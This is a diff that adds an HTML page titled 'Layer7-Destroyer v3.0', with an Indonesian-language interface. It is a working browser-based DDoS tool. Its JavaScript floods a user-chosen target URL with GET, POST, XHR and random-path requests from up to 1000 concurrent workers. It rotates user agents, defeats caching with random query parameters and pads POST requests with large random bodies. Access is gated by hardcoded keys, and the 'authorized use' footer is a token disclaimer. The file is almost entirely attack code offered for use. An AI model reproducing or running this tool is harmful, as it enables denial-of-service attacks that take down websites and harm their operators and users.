@@ -1,0 +1,555 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Layer7-Destroyer | LexzyModss Engine v3.0</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Courier New', monospace;
+        }
+        body {
+            background: #0f0f0f;
+            color: #00ff00;
+            padding: 20px;
+            overflow-x: hidden;
+        }
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            border: 2px solid #ff0000;
+            border-radius: 10px;
+            padding: 30px;
+            background: rgba(0, 0, 0, 0.85);
+            box-shadow: 0 0 40px #ff0000;
+        }
+        h1 {
+            text-align: center;
+            font-size: 2.8rem;
+            margin-bottom: 10px;
+            text-shadow: 0 0 10px #ff0000;
+        }
+        .subtitle {
+            text-align: center;
+            color: #ff3333;
+            margin-bottom: 30px;
+            font-size: 1.2rem;
+        }
+        .panel {
+            background: #111;
+            border: 1px solid #333;
+            border-radius: 8px;
+            padding: 20px;
+            margin-bottom: 25px;
+        }
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: bold;
+            color: #00ccff;
+        }
+        input, select, button {
+            width: 100%;
+            padding: 12px;
+            margin-bottom: 15px;
+            border-radius: 5px;
+            border: 1px solid #444;
+            background: #222;
+            color: #fff;
+            font-size: 1rem;
+        }
+        button {
+            background: linear-gradient(45deg, #ff0000, #990000);
+            color: white;
+            font-weight: bold;
+            cursor: pointer;
+            border: none;
+            transition: 0.3s;
+        }
+        button:hover {
+            background: linear-gradient(45deg, #cc0000, #ff3333);
+            box-shadow: 0 0 15px #ff0000;
+        }
+        button:disabled {
+            background: #333;
+            color: #666;
+            cursor: not-allowed;
+        }
+        .status {
+            background: #000;
+            border: 1px solid #00ff00;
+            border-radius: 5px;
+            padding: 15px;
+            margin-top: 20px;
+            min-height: 100px;
+            overflow-y: auto;
+            font-family: monospace;
+            font-size: 0.9rem;
+            white-space: pre-wrap;
+        }
+        .log-line {
+            margin-bottom: 5px;
+            padding: 5px;
+            border-left: 3px solid #ff0000;
+        }
+        .success { color: #00ff00; }
+        .error { color: #ff3333; }
+        .warning { color: #ffff00; }
+        .info { color: #00ccff; }
+        .attack-stats {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 15px;
+            margin-top: 20px;
+        }
+        .stat-box {
+            background: #1a1a1a;
+            border: 1px solid #444;
+            border-radius: 8px;
+            padding: 15px;
+            text-align: center;
+        }
+        .stat-value {
+            font-size: 2rem;
+            font-weight: bold;
+            color: #ff0000;
+        }
+        .stat-label {
+            font-size: 0.9rem;
+            color: #aaa;
+        }
+        .api-section {
+            border: 1px solid #00ccff;
+            padding: 15px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            background: rgba(0, 100, 150, 0.1);
+        }
+        footer {
+            text-align: center;
+            margin-top: 30px;
+            color: #666;
+            font-size: 0.8rem;
+        }
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔥 LAYER7-DESTROYER v3.0 🔥</h1>
+        <p class="subtitle">Lexzy Modss Engine | API Key Protected System</p>
+
+        <!-- API KEY SECTION -->
+        <div class="panel api-section" id="apiSection">
+            <label for="apiKey">🔑 MASUKKAN API KEY UNTUK MENGAKSES</label>
+            <input type="password" id="apiKey" placeholder="Masukkan API Key di sini...">
+            <button id="verifyKeyBtn">✅ VERIFY & UNLOCK TOOL</button>
+            <div class="log-line info" id="keyStatus">Status: Tool terkunci. Masukkan API key yang valid.</div>
+        </div>
+
+        <!-- MAIN TOOL (HIDDEN INITIALLY) -->
+        <div id="mainTool" class="hidden">
+            <div class="panel">
+                <label for="targetURL">🎯 Target URL (contoh: https://target.com)</label>
+                <input type="text" id="targetURL" placeholder="https://example.com" value="">
+
+                <label for="attackMode">⚙️ Attack Mode</label>
+                <select id="attackMode">
+                    <option value="GET">GET Flood (Standard)</option>
+                    <option value="POST">POST Flood (Data Overload)</option>
+                    <option value="XHR">XHR Multi-Request (GANAS)</option>
+                    <option value="MIXED">MIXED - All Methods</option>
+                    <option value="RANDOM_PATH">Random Path Flood</option>
+                </select>
+
+                <label for="threads">🧵 Threads (Simultan Request)</label>
+                <input type="number" id="threads" min="1" max="1000" value="150">
+
+                <label for="delay">⏱️ Delay antar Request (ms) - 0 = MAX SPEED</label>
+                <input type="number" id="delay" min="0" max="1000" value="0">
+
+                <button id="startBtn">🚀 LAUNCH ATTACK</button>
+                <button id="stopBtn" disabled>🛑 STOP ATTACK</button>
+                <button id="resetBtn" style="background: #333;">🔄 RESET STATS</button>
+            </div>
+
+            <div class="attack-stats">
+                <div class="stat-box">
+                    <div class="stat-value" id="requestCount">0</div>
+                    <div class="stat-label">Requests Sent</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="successCount">0</div>
+                    <div class="stat-label">Success (200/404)</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="errorCount">0</div>
+                    <div class="stat-label">Errors</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="speed">0</div>
+                    <div class="stat-label">Req/Second</div>
+                </div>
+            </div>
+
+            <div class="panel">
+                <label>📡 Attack Logs</label>
+                <div class="status" id="logContainer">
+                    <div class="log-line info">Tool unlocked. Configure attack parameters.</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <footer>
+        Lexzy Modss Engine v3.0 | API Key Protected | For Authorized Use Only
+    </footer>
+
+    <script>
+        // ============================
+        // API KEY CONFIGURATION
+        // ============================
+        // GANTI API KEY DI BAWAH INI SESUAI KEINGINAN
+        const VALID_API_KEYS = [
+            "LEXZY-DDOS-404-2024",  // Default key 1
+            "DESTROYER-V3-ACCESS",  // Default key 2
+            "159357",               // Key angka
+            "GANASMAX-TOOL"         // Key alternatif
+        ];
+        // ============================
+
+        // Global variables
+        let attackActive = false;
+        let requestCounter = 0;
+        let successCounter = 0;
+        let errorCounter = 0;
+        let speedCounter = 0;
+        let speedInterval;
+        let workers = [];
+        let isToolUnlocked = false;
+
+        // DOM elements
+        const apiSection = document.getElementById('apiSection');
+        const mainTool = document.getElementById('mainTool');
+        const apiKeyInput = document.getElementById('apiKey');
+        const verifyKeyBtn = document.getElementById('verifyKeyBtn');
+        const keyStatus = document.getElementById('keyStatus');
+        
+        const targetURL = document.getElementById('targetURL');
+        const attackMode = document.getElementById('attackMode');
+        const threads = document.getElementById('threads');
+        const delay = document.getElementById('delay');
+        const startBtn = document.getElementById('startBtn');
+        const stopBtn = document.getElementById('stopBtn');
+        const resetBtn = document.getElementById('resetBtn');
+        const requestCountEl = document.getElementById('requestCount');
+        const successCountEl = document.getElementById('successCount');
+        const errorCountEl = document.getElementById('errorCount');
+        const speedEl = document.getElementById('speed');
+        const logContainer = document.getElementById('logContainer');
+
+        // API Key verification
+        function verifyAPIKey() {
+            const inputKey = apiKeyInput.value.trim();
+            
+            if (VALID_API_KEYS.includes(inputKey)) {
+                // Key valid
+                isToolUnlocked = true;
+                apiSection.style.display = 'none';
+                mainTool.classList.remove('hidden');
+                keyStatus.textContent = "Status: ✅ API Key valid. Tool unlocked.";
+                keyStatus.className = "log-line success";
+                addLog("✅ API Key verified. Tool unlocked successfully.", "success");
+                addLog("🔓 Access granted to Layer7-Destroyer v3.0", "info");
+                
+                // Store in session storage (optional)
+                sessionStorage.setItem('ddos_auth', 'true');
+                
+                return true;
+            } else {
+                // Key invalid
+                keyStatus.textContent = "Status: ❌ API Key invalid. Coba lagi.";
+                keyStatus.className = "log-line error";
+                apiKeyInput.style.border = "2px solid #ff0000";
+                addLog("❌ Invalid API Key. Access denied.", "error");
+                
+                // Shake effect
+                apiSection.style.animation = "shake 0.5s";
+                setTimeout(() => {
+                    apiSection.style.animation = "";
+                }, 500);
+                
+                return false;
+            }
+        }
+
+        // Log function
+        function addLog(message, type = 'info') {
+            const logLine = document.createElement('div');
+            logLine.className = `log-line ${type}`;
+            logLine.textContent = `[${new Date().toLocaleTimeString()}] ${message}`;
+            logContainer.appendChild(logLine);
+            logContainer.scrollTop = logContainer.scrollHeight;
+        }
+
+        // Update stats
+        function updateStats() {
+            requestCountEl.textContent = requestCounter;
+            successCountEl.textContent = successCounter;
+            errorCountEl.textContent = errorCounter;
+        }
+
+        // Speed calculation
+        function startSpeedCounter() {
+            speedInterval = setInterval(() => {
+                speedEl.textContent = speedCounter;
+                speedCounter = 0;
+            }, 1000);
+        }
+
+        // Random user-agent
+        function getRandomUserAgent() {
+            const agents = [
+                'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0',
+                'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Mozilla/5.0 (iPhone; CPU iPhone OS 17_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.2 Mobile/15E148 Safari/604.1',
+                'Mozilla/5.0 (Android 14; Mobile; rv:121.0) Gecko/121.0 Firefox/121.0'
+            ];
+            return agents[Math.floor(Math.random() * agents.length)];
+        }
+
+        // Generate random data for POST
+        function generateRandomData() {
+            const length = Math.floor(Math.random() * 10000) + 5000;
+            let result = '';
+            const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789!@#$%^&*()_+-=[]{}|;:,.<>?';
+            for (let i = 0; i < length; i++) {
+                result += chars.charAt(Math.floor(Math.random() * chars.length));
+            }
+            return result;
+        }
+
+        // Generate random path for RANDOM_PATH mode
+        function generateRandomPath() {
+            const paths = [
+                '/wp-admin/', '/admin/', '/phpmyadmin/', '/config/', '/api/', 
+                '/v1/users', '/search', '/login', '/register', '/dashboard',
+                '/test', '/debug', '/backup', '/old/', '/new/', '/tmp/',
+                '/'.concat(Math.random().toString(36).substring(7))
+            ];
+            return paths[Math.floor(Math.random() * paths.length)];
+        }
+
+        // Single attack request
+        async function sendAttackRequest(url, mode) {
+            const controller = new AbortController();
+            const timeout = setTimeout(() => controller.abort(), 8000);
+
+            try {
+                let finalUrl = url;
+                if (mode === 'RANDOM_PATH') {
+                    finalUrl = url + generateRandomPath() + '?rand=' + Math.random();
+                } else {
+                    finalUrl = url + '?rand=' + Math.random() + '&cache=' + Date.now();
+                }
+
+                let options = {
+                    method: mode === 'POST' ? 'POST' : 'GET',
+                    headers: {
+                        'User-Agent': getRandomUserAgent(),
+                        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8',
+                        'Accept-Language': 'en-US,en;q=0.5',
+                        'Accept-Encoding': 'gzip, deflate, br',
+                        'Cache-Control': 'no-cache, no-store, must-revalidate',
+                        'Pragma': 'no-cache',
+                        'Connection': 'keep-alive',
+                        'Upgrade-Insecure-Requests': '1',
+                        'Sec-Fetch-Dest': 'document',
+                        'Sec-Fetch-Mode': 'navigate',
+                        'Sec-Fetch-Site': 'cross-site'
+                    },
+                    signal: controller.signal,
+                    mode: 'no-cors',
+                    credentials: 'omit'
+                };
+
+                if (mode === 'POST') {
+                    options.headers['Content-Type'] = 'application/x-www-form-urlencoded';
+                    options.body = `data=${encodeURIComponent(generateRandomData())}&timestamp=${Date.now()}&rand=${Math.random()}`;
+                }
+
+                const start = Date.now();
+                const response = await fetch(finalUrl, options);
+                const end = Date.now();
+                clearTimeout(timeout);
+
+                requestCounter++;
+                speedCounter++;
+
+                if (response.status === 404 || response.status === 200 || response.status === 403) {
+                    successCounter++;
+                    addLog(`Request ${requestCounter}: ${response.status} in ${end - start}ms`, 'success');
+                } else {
+                    errorCounter++;
+                    addLog(`Request ${requestCounter}: ${response.status} in ${end - start}ms`, 'warning');
+                }
+
+                updateStats();
+            } catch (error) {
+                clearTimeout(timeout);
+                requestCounter++;
+                errorCounter++;
+                speedCounter++;
+                addLog(`Request ${requestCounter}: Error - ${error.message}`, 'error');
+                updateStats();
+            }
+        }
+
+        // XHR Multi-Request (GANAS MODE)
+        function xhrMultiAttack(url, count) {
+            for (let i = 0; i < count; i++) {
+                const xhr = new XMLHttpRequest();
+                xhr.open('GET', url + '?rand=' + Math.random() + '&xhr=' + i, true);
+                xhr.setRequestHeader('User-Agent', getRandomUserAgent());
+                xhr.setRequestHeader('X-Requested-With', 'XMLHttpRequest');
+                xhr.timeout = 6000;
+
+                xhr.onload = function() {
+                    requestCounter++;
+                    speedCounter++;
+                    if (this.status === 404 || this.status === 200 || this.status === 403) {
+                        successCounter++;
+                    } else {
+                        errorCounter++;
+                    }
+                    updateStats();
+                };
+
+                xhr.ontimeout = xhr.onerror = function() {
+                    requestCounter++;
+                    errorCounter++;
+                    speedCounter++;
+                    updateStats();
+                };
+
+                xhr.send();
+            }
+        }
+
+        // Main attack function
+        function startAttack() {
+            // Check if tool is unlocked
+            if (!isToolUnlocked) {
+                addLog("❌ Tool locked. Verify API key first.", "error");
+                return;
+            }
+
+            const url = targetURL.value.trim();
+            if (!url || !url.startsWith('http')) {
+                addLog('Masukkan target URL yang valid (https://...)', 'error');
+                return;
+            }
+
+            attackActive = true;
+            startBtn.disabled = true;
+            stopBtn.disabled = false;
+            addLog(`🔥 ATTACK STARTED on ${url}`, 'warning');
+            addLog(`Mode: ${attackMode.value}, Threads: ${threads.value}, Delay: ${delay.value}ms`, 'info');
+
+            startSpeedCounter();
+
+            const threadCount = parseInt(threads.value);
+            const delayTime = parseInt(delay.value);
+            const mode = attackMode.value;
+
+            // Worker function
+            function attackWorker() {
+                if (!attackActive) return;
+
+                if (mode === 'XHR') {
+                    xhrMultiAttack(url, 7); // 7 XHR per worker
+                } else if (mode === 'MIXED') {
+                    const methods = ['GET', 'POST', 'RANDOM_PATH'];
+                    const selectedMethod = methods[Math.floor(Math.random() * methods.length)];
+                    sendAttackRequest(url, selectedMethod);
+                } else {
+                    sendAttackRequest(url, mode);
+                }
+
+                if (delayTime > 0) {
+                    setTimeout(attackWorker, delayTime);
+                } else {
+                    // MAX SPEED
+                    setTimeout(attackWorker, 0);
+                }
+            }
+
+            // Start workers
+            workers = [];
+            for (let i = 0; i < threadCount; i++) {
+                workers.push(setTimeout(attackWorker, i * 5));
+            }
+        }
+
+        // Stop attack
+        function stopAttack() {
+            attackActive = false;
+            workers.forEach(worker => clearTimeout(worker));
+            workers = [];
+            startBtn.disabled = false;
+            stopBtn.disabled = true;
+            clearInterval(speedInterval);
+            addLog('🛑 ATTACK STOPPED', 'error');
+        }
+
+        // Reset stats
+        function resetStats() {
+            requestCounter = 0;
+            successCounter = 0;
+            errorCounter = 0;
+            speedCounter = 0;
+            updateStats();
+            speedEl.textContent = "0";
+            logContainer.innerHTML = '<div class="log-line info">Stats reset. Ready for new attack.</div>';
+            addLog("Stats reset successfully.", "info");
+        }
+
+        // Event listeners
+        verifyKeyBtn.addEventListener('click', verifyAPIKey);
+        apiKeyInput.addEventListener('keypress', (e) => {
+            if (e.key === 'Enter') {
+                verifyAPIKey();
+            }
+        });
+
+        startBtn.addEventListener('click', startAttack);
+        stopBtn.addEventListener('click', stopAttack);
+        resetBtn.addEventListener('click', resetStats);
+
+        // Auto-focus on API key input
+        apiKeyInput.focus();
+
+        // Check if already authenticated (from session storage)
+        if (sessionStorage.getItem('ddos_auth') === 'true') {
+            isToolUnlocked = true;
+            apiSection.style.display = 'none';
+            mainTool.classList.remove('hidden');
+            addLog("Session restored. Tool already unlocked.", "success");
+        } else {
+            addLog("🔒 Tool locked. Enter API key to unlock.", "warning");
+        }
+
+        // Initial log
+        addLog('Layer7-Destroyer v3.0 loaded.', 'info');
+        addLog(`Valid API Keys: ${VALID_API_KEYS.length} keys configured`, 'info');
+        addLog('Note: Use responsibly. Unauthorized access prohibited.', 'warning');
+    </script>
+</body>
+</html>
